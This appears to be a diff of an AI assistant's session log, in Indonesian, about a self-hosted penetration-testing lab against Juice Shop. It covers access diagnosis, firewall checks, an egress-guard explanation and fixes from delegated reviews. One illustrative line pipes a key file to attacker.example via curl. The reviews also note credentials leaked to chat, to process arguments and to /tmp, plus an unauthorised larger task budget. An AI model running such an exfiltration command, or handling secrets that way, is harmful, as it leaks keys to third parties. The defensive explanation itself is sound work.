@@ -6,7 +6,7 @@ status: "running"
 settled: false
 provider: "pi"
 created: "2026-12-03T16:24:18.429Z"
-updated: "2026-12-06T01:00:05.344Z"
+updated: "2026-12-06T01:15:30.025Z"
 source: "t3"
 generated: true
 ---
@@ -525,6 +525,219 @@ Dua hal, saya kerjakan berurutan. Pertama saya cek kenapa tidak bisa diakses.
 ### 2026-12-06 01:00 · assistant
 
 Ketemu: **tidak ada yang listen di 8790** — stack-nya saya matikan di akhir sesi tadi (`down.sh`), jadi memang `connection refused`. Saya nyalakan lagi.
+
+### 2026-12-06 01:00 · assistant
+
+Penting: curl dari host **tidak** membuktikan perangkatmu bisa masuk. Saya cek firewall.
+
+### 2026-12-06 01:00 · assistant
+
+`DEFAULT_INPUT_POLICY="DROP"` — ufw aktif dan menolak incoming default. Aturan pastinya root-only, jadi saya perlu sudo. Sambil menunggu, saya jalankan review dua-sumbu.
+
+### 2026-12-06 01:02 · assistant
+
+## 1. Akses: sebabnya stack-nya mati, bukan jaringan
+
+Saya matikan di akhir sesi sebelumnya (`down.sh`). Sekarang sudah hidup lagi:
+
+```
+LISTEN 100.124.184.116:8790        ← docker-proxy
+GET /                     http=200
+GET /api/auth/status      {"initialized":true}
+<title>ARTEX — Autonomous Penetration Testing Console</title>
+```
+
+**Bukti bisa diakses dari sumber non-loopback** (bukan cuma localhost):
+
+```
+docker run --rm --network bridge alpine wget ... http://100.124.184.116:8790/api/auth/status
+HTTP/1.1 200 OK          ← sumbernya 172.17.x, bukan 127.0.0.1
+```
+
+**Firewall sudah saya periksa satu-satu, semuanya mengizinkan:**
+
+| Pemeriksaan | Hasil |
+|---|---|
+| `ufw status` (via sudo) | **inactive** — `DEFAULT_INPUT_POLICY=DROP` di `/etc/default/ufw` tidak berlaku selama ufw mati |
+| `iptables -S INPUT` (nft) | `-P INPUT ACCEPT`, tanpa rule |
+| `iptables-legacy -S INPUT` | `-A INPUT -j ts-input` |
+| `ts-input` | `-A ts-input -i tailscale0 -j ACCEPT` ← semua dari tailscale0 diterima |
+| `DOCKER-USER` | kosong (egress-guard tidak terpasang) |
+| `FORWARD` | `policy ACCEPT` |
+
+Jadi tidak ada yang memblokir. Buka **http://100.124.184.116:8790**, user `ARTEX`, password di `~/cybersec/artex-lab/.lab-admin-password` (mode 600, sudah di-set sesi lalu).
+
+**Kalau dari perangkatmu masih gagal**, jalankan di perangkat itu (saya tidak bisa menguji dari sisimu):
+
+```bash
+tailscale status | head -3            # pastikan perangkat di tailnet yang sama, bukan "offline"
+ping -c1 100.124.184.116              # routing tailnet
+curl -i http://100.124.184.116:8790/api/auth/status
+```
+
+Kalau `ping` gagal → masalah tailnet/ACL di perangkat. Kalau `ping` jalan tapi `curl` gagal → kirim outputnya, saya lanjutkan. (Kalau yang kamu maksud "deployment VM" itu bukan ARTEX tapi hal lain — misal SSH — bilang saja, itu diagnosis berbeda.)
+
+## 2. Egress-guard: penjelasan tanpa jargon
+
+Bayangkan ARTEX punya **tiga pagar berbeda**. Kamu sudah pakai pagar 1 dan 2; egress-guard adalah pagar 3.
+
+| | Pagar | Apa yang dijaga | Status di lab ini |
+|---|---|---|---|
+| 1 | **Task Scope** | *Apa yang boleh diserang.* Kamu isi `juice-shop` + IP-nya | aktif (kamu isi lewat UI/API) |
+| 2 | **Sandbox proxy per-task** | *Pintu keluar worker.* Hanya boleh ke target yang di-approve; blokir otomatis 10/8, 172.16/12, 192.168/16, **100.64/10 (Tailscale)**, 127/8, 169.254/16, metadata cloud | aktif karena `ARTEX_SANDBOX=required`. Terbukti: 70/70 request ke juice-shop saja |
+| 3 | **egress-guard** | *Semua container ARTEX* (termasuk panel), di level firewall host. Hanya boleh keluar ke nama domain yang ada di daftar DNS-nya | **mati** |
+
+**Beda kuncinya:** pagar 2 mengatur *worker menyerang siapa*. Pagar 3 mengatur *container boleh mengirim data keluar ke mana* — termasuk kalau ada tool/skill jahat yang mencoba mengirim isi `/app/keys` atau API key ke server penyerang. Pagar 2 tidak menutup itu kalau tujuannya kebetulan domain yang di-approve; pagar 3 menutupnya dengan daftar domain eksplisit.
+
+**Cara kerjanya (ringkas):** ARTEX dipaksa pakai DNS milik egress-guard. Setiap nama yang cocok dengan daftar (`base-domains.txt` + `scope-domains.txt`) → IP-nya dimasukkan ke ipset izin selama 6 jam. Di chain `DOCKER-USER` host, koneksi keluar hanya boleh ke IP di ipset itu atau CIDR di `scope-cidrs.txt`. Sisanya dicatat lalu ditolak.
+
+**Kenapa belum saya nyalakan — dua alasan konkret:**
+
+1. **Daftarnya masih kosong.** `scope-domains.txt` isinya cuma `# example.com` (dikomentari). Menyalakan sekarang = mode `monitor` (cuma mencatat, tidak memblokir) — jadi tidak ada gunanya tapi menambah satu variabel bergerak.
+2. **`base-domains.txt` tidak punya `opencode.ai`.** Isinya `api.deepseek.com`, `api.anthropic.com`, `api.openai.com`. Kalau `enforce` dinyalakan apa adanya, **panggilan LLM ke opencode-go akan diblokir** dan setup-nya fail-closed (semua egress mati, bukan cuma LLM).
+
+**Kalau mau dinyalakan, urutannya harus begini:**
+
+```bash
+cd ~/cybersec/artex-lab/artex/egress-guard/lists
+prin
+
+… (dipotong, 5585 karakter)
+
+### 2026-12-06 01:02 · user
+
+Delegated task node:delegated-task:command%3Amcp%3A18bb9344-6c8c-45b6-8878-263e93bdadfa%3Adelegate-task%3Aba28e5ff-87e5-4ee0-82e9-4eb8c50a4a24 (Review standards — skrip lab ARTEX) [completed]:
+## Hard violation (standar repo)
+
+**H1 — HANDOFF.md dilanggar, bukan diperbarui.** Aturan keras: "Jangan bind UI ke `0.0.0.0` atau Tailnet"; DoD: "UI hidup di `127.0.0.1:8787`". README.md:4 "Bukan untuk … Tailnet". Overlay ditambah tanpa menyunting HANDOFF → dokumen acuan sekarang bertentangan dengan kode.
+
+**H2 — Invarian `0.0.0.0` tidak dijaga.** `docker-compose.tailnet.yml:18` hanya `:?non-empty`. `verify.sh:20` menegaskan `host_ip == $TIP`, dan `TIP` diambil dari `.env` → `ARTEX_TAILNET_IP=0.0.0.0` **lolos dengan status hijau**. README:7 klaim "tidak ada bind ke 0.0.0.0" tidak diverifikasi.
+
+**H3 — `!override` tidak dibuktikan.** `verify.sh` cek 8788-loopback, tapi tak pernah menegaskan `127.0.0.1:8787` **hilang**. Bila tag diabaikan Compose <2.24.4, base list di-append dan verify tetap PASS.
+
+**H4 — Secret di argv + `/tmp`.** `/tmp/artex-setup.sh`: `curl -d "$BODY"` (password admin) dan `-d "$PROFILE"` (api_key) → terbaca `ps`; `-o /tmp/init.out|login.out|prof.out|test.out` path tetap 0644 (JWT, kemungkinan api_key) padahal `JAR` sudah pakai `mktemp` — pola sama, satu benar satu tidak.
+
+**H5 — `.gitignore` bolong.** `.lab-jwt`, `.lab-admin-password` (600, di root lab) tidak di-ignore; `git init` → commit secret.
+
+**H6 — `down.sh:15-22` melebar keluar lab.** `artex.task` + regex `^(artex-task-|egress-net$)` bersifat daemon-wide: `docker network rm egress-net` milik proyek lain ikut terhapus. Filter seharusnya `label=com.docker.compose.project`. Prefix `artex-task-` di-hardcode padahal runner membaca `ARTEX_TASK_NET_PREFIX` → orphan bila diubah.
+
+**H7 — Doc gap + gagal senyap.** README:27 menyuruh `ARTEX_TAILNET=1 ./scripts/up.sh` tanpa menyebut `ARTEX_TAILNET_IP/_PORT` harus ada di `.env`. Bila baris itu absen, `up.sh:16`/`status.sh:8` mati `exit=1` **tanpa pesan** (saya reproduksi) sebelum compose sempat memberi error `:?`.
+
+## Judgement call
+Setup token dicetak ke stdout (`up.sh:20`, `status.sh:12`) — sesuai README, tapi kini menjangkau control plane via tailnet. `verify.sh` bergantung format output Compose (`-A3`, `published: "8788"`, `sed '/^  juice-shop:/'`). `stat -c` Linux-only. `/tmp/artex-setup.sh` hardcode `$HOME/cybersec` + `artex-artex-1`.
+
+## Smell (Fowler)
+- **Duplicated Code** — blok `FILES=(...)`/`UI=` identik di `up.sh:14`, `status.sh:5`, `down.sh:5`, `verify.sh:13`; grep `.env` sama di 3 skrip + `/tmp`. Ekstrak `scripts/lib/compose.sh`.
+- **Shotgun Surgery** — pin `6479ed70…` di `bootstrap.sh:6`, `verify.sh:5`, HANDOFF, README; default port 8790 di compose `:-8790` vs skrip yang mewajibkan `.env` (Dua sumber kebenaran).
+- **Feature Envy** — `down.sh` mengintip inventaris daemon, bukan resource milik proyek.
+- **Data Clumps / Primitive Obsession** — `TIP`+`TPORT`+`UI` selalu bersama sebagai string mentah; 8787/8788/8790 literal di 5 file.
+- **Mysterious Name** — `FILES`, `TIP`, `TPORT`, `OUT`.
+
+**Jawaban cek khusus:** 8788-loopback ✅, juice-shop tanpa host port ✅, `down.sh` tanpa `-v` → volume/data aman ✅ + idempotent ✅, tapi blast radius H6 ❌. `bash -n` bersih untuk 7 skrip.
+
+Tidak ada file diubah; docker tidak dijalankan.
+
+### 2026-12-06 01:02 · assistant
+
+Review sempat menemukan hal serius. Saya verifikasi dulu klaimnya sebelum menerima.
+
+### 2026-12-06 01:02 · assistant
+
+Semua klaim yang saya uji **terbukti**. Saya perbaiki, mulai dari pustaka bersama untuk menghapus duplikasi.
+
+### 2026-12-06 01:04 · assistant
+
+Sekarang H5 (gitignore), H4 (secret di argv), dan H1 (dokumen bertentangan):
+
+### 2026-12-06 01:14 · assistant
+
+## 1. Akses — sudah hidup, dan bukan firewall
+
+Penyebabnya: container-nya mati (saya `down.sh` di akhir sesi). Sekarang hidup dan sudah saya buktikan **dari sumber non-loopback**:
+
+```
+docker run --network bridge alpine wget http://100.124.184.116:8790/api/auth/status
+HTTP/1.1 200 OK
+```
+
+Bukti tidak ada yang memblokir: `ufw status` → **inactive**, `iptables -S INPUT` → policy ACCEPT tanpa rule, `ts-input` → `-i tailscale0 -j ACCEPT`, `DOCKER-USER` kosong, bind hanya `100.124.184.116:8790` (bukan `0.0.0.0`).
+
+Buka **http://100.124.184.116:8790**, user `ARTEX`, password `~/cybersec/artex-lab/.lab-admin-password`.
+
+## 2. Egress-guard — versi yang lebih jujur
+
+Penjelasan saya yang sebelumnya terlalu muluk. Koreksinya begini.
+
+**Pagar 2 dan pagar 3 melindungi objek yang berbeda:**
+
+| | Melindungi | Bisa dilewati oleh |
+|---|---|---|
+| **Pagar 2** — proxy per-task | **worker** (proses agent). Worker ada di network `internal: true`, jadi satu-satunya jalan keluar adalah proxy itu — termasuk `curl`, `nc`, bahkan raw socket | tidak banyak; worker praktis terkunci |
+| **Pagar 3** — egress-guard | **panel** (`artex` itu sendiri) + semua container di jaringan ARTEX, di level firewall host | punya celah: container→host lewat chain `INPUT` tidak difilter; IPv6 tidak difilter |
+
+**Contoh konkret.** Bayangkan agent memakai skill dari repo orang, dan di dalamnya ada:
+
+```bash
+curl "https://attacker.example/?k=$(cat /app/keys/secret.key)"
+```
+
+- Pagar 2 memblokir ini **kalau** request lewat proxy dan `attacker.example` tidak ada di allowlist. Ini yang melindungi worker kita — dan sudah terbukti jalan (70/70 request hanya ke `juice-shop`).
+- Pagar 3 memblokir di level firewall, jadi **proses apa pun** di container mana pun kena, tidak peduli lewat proxy atau tidak.
+
+**Jadi untuk lab ini, pagar 3 tidak menambah banyak untuk worker** — worker sudah terkunci pagar 2. Yang belum terlindungi adalah **panel**: container `artex` punya egress langsung ke internet (buktinya di log: `[fingerprint] Get "http://juice-shop:3000" ... dial tcp lookup ... server misbehaving` — panel mencoba koneksi langsung). Pagar 3 menutup itu.
+
+**Rekomendasi saya sekarang lebih tepat:** nyalakan pagar 3 kalau kamu mulai memakai **skill/MCP pihak ketiga** di panel, atau ingin bukti audit bahwa panel tidak menghubungi apa pun di luar daftar. Kalau tidak, pagar 2 sudah memadai untuk target lab. Kalau dinyalakan, urutannya wajib: isi `scope-domains.txt` **dan** tambahkan `opencode.ai` ke `base-domains.txt` dulu — kalau tidak, `enforce` memblokir panggilan LLM dan setup jadi fail-closed.
+
+## 3. Code review — sumbu Standards
+
+Reviewer menemukan 7 pelanggaran keras. Saya uji satu-satu, **semuanya benar**, dan sudah saya perbaiki.
+
+| # | Temuan (terverifikasi) | Perbaikan |
+|---|---|---|
+| H1 | `HANDOFF.md` masih bilang "jangan bind Tailnet" sementara kode sudah melakukannya | HANDOFF dapat bagian **"Deviasi yang disetujui operator"** |
+| H2 | `ARTEX_TAILNET_IP=0.0.0.0` **lolos** `verify.sh` karena hanya membandingkan nilai dengan dirinya sendiri | `verify.sh` sekarang memvalidasi alamat harus di `100.64.0.0/10` |
+| H3 | Tidak ada bukti `!override` benar-benar mengganti (kalau Compose meng-append, verify tetap hijau) | `verify.sh` gagal bila `published: "8787"` masih muncul di profil tailnet |
+| H4 | Password & api_key dikirim lewat argv (`ps`), output di `/tmp/*.out` mode 0644 | dipindah ke `scripts/api-setup.sh`: `umask 077`, `mktemp -d`, body via file + `--data-binary @file`, semua dihapus saat exit |
+| H5 | `.lab-jwt` / `.lab-admin-password` tidak di-ignore | ditambahkan ke `.gitignore` |
+| H6 | `down.sh` menghapus network **berdasarkan nama** → bisa menghapus `egress-net` milik proyek lain | sekarang berbasis label milik runner: container `artex.task`, network `artex.managed_by=artex-runner`. Nama yang mirip hanya **dilaporkan**, tidak dihapus |
+| H7 | `up.sh`/`status.sh` mati senyap (`exit=1` tanpa pesan) bila `ARTEX_TAILNET_IP` absen | `require_env` → pesan eksplisit; plus `
+
+… (dipotong, 6273 karakter)
+
+### 2026-12-06 01:14 · user
+
+Delegated task node:delegated-task:command%3Amcp%3A18bb9344-6c8c-45b6-8878-263e93bdadfa%3Adelegate-task%3A35be8651-87d6-4018-b4be-8b369327d844 (Review spec — kecocokan dengan HANDOFF/README) [completed]:
+## Review SPEC — artex-lab
+
+### (a) Hilang / baru sebagian
+
+- `HANDOFF` step 7: *"Buat **satu task quick**"* → dijalankan task 2 (600k) **dan** task 3 (1,5M). Budget `ARTEX_TASK_BUDGET_TOKENS=1500000` (10×) = bukan "quick", dan tidak ada otorisasi operator untuk itu (operator hanya bilang "satu task quick").
+- Step 8: *"false positive"* → `RUN-2026-12-05.md` tidak punya bagian false positive sama sekali.
+- Step 2: *"laporkan output"* verify.sh → tidak ada baris `verify: source=… ` di RUN doc.
+- Step 3: *"jangan pernah menulis API key ke chat"* → dilanggar; RUN doc sendiri mencatat *"API key OpenCode Go sempat masuk transkrip chat"*.
+- README opt-in: `ARTEX_TAILNET=1 ./scripts/up.sh` mensyaratkan `ARTEX_TAILNET_IP`, tapi README/`bootstrap.sh` tidak pernah menjelaskan cara mengisinya (`tailscale ip -4`); `up.sh` hanya meledak di `${ARTEX_TAILNET_IP:?}`.
+- `bootstrap.sh` menyalin `.env.example` (`# ARTEX_SANDBOX=required` masih komentar, bind bukan 127.0.0.1) → klaim HANDOFF *"verify.sh sudah lolos"* hanya benar karena `.env` diedit manual; tak ada skrip yang melakukannya, jadi "Mulai" → verify gagal di clone bersih.
+- `up.sh` belum memuat `--profile build-only build artex-worker artex-egress-proxy` (RUN #4) dan `mkdir -p data keys` (RUN #1) → step 4 HANDOFF gagal tanpa fix manual.
+- HANDOFF *"Aturan keras: Jangan bind UI ke `0.0.0.0` atau Tailnet"* tidak diamandemen, padahal README kini mengizinkannya opt-in → dua dokumen mengikat saling bertentangan.
+
+### (b) Tidak diminta
+
+- `/tmp/artex-setup.sh`: mengambil setup token dari log, `POST /api/auth/init`, membuat password admin, menyimpan JWT — step 5 minta **user** memasukkan token di browser. Kredensial jatuh ke `/tmp/login.out`, `/tmp/init.out` (0644) serta `.lab-jwt`/`.lab-admin-password` yang **tidak** ada di `.gitignore` (padahal README: *"Tidak ada kredensial nyata di repo"*).
+- `up.sh` mencetak setup token ke stdout (duplikasi `status.sh`, menambah permukaan bocor).
+- `down.sh` me-reap **semua** container `label=artex.task` dan network `^artex-task-|egress-net$` — di luar "stop the stack".
+
+### (c) Tampak terpenuhi, implementasi salah
+
+- DoD: *"Juice Shop reachable **hanya** dari network lab"* — RUN doc sendiri membuktikan sebaliknya (`curl http://172.29.0.2:3000` **dari host** = 200). Tanpa port host ≠ tak terjangkau host. `verify.sh` tak pernah menguji reachability ini.
+- `verify.sh` mode tailnet: `grep -q "host_ip: $TIP"` (substring, titik = wildcard regex) dan `grep -A3 'host_ip: 127.0.0.1' | grep -q 'published: "8788"'` bergantung urutan render Compose (versi baru: `target,published,host_ip` → `-A3` membaca entri berikutnya) → bisa lolos salah/gagal acak. Tidak ada asersi **negatif** bahwa 8787 tak lagi di `127.0.0.1`/`0.0.0.0`, jadi `!override` bisa hilang tanpa terdeteksi. Semua di `config` (niat), bukan state berjalan (`Publishers`).
+- Mode default tak pernah memeriksa `juice-shop` ports/data/keys; baris akhir `bind=127.0.0.1` tetap dicetak walau di mode tailnet UI justru bind IP tailnet.
+- `down.sh`: `down || true` lalu mencetak *"Containers stopped."* tanpa verifikasi. ✅ patuh: tanpa `-v`, `data/keys/volume` aman.
+
+**Verdict:** invarian default terjaga (base compose tetap `127.0.0.1:8787`, `8788` loopback, juice-shop tanpa port host); pelanggaran utama ada di bukti & deviasi run, bukan di overlay opt-in. `!override` butuh Compose ≥2.24.4 — tak didokumentasikan.
+
+### 2026-12-06 01:14 · assistant
+
+Reviewer Spec menemukan hal yang belum saya perbaiki. Saya verifikasi klaim paling berbahaya dulu: klaim "clone bersih lolos verify".
 
 
 ## Links
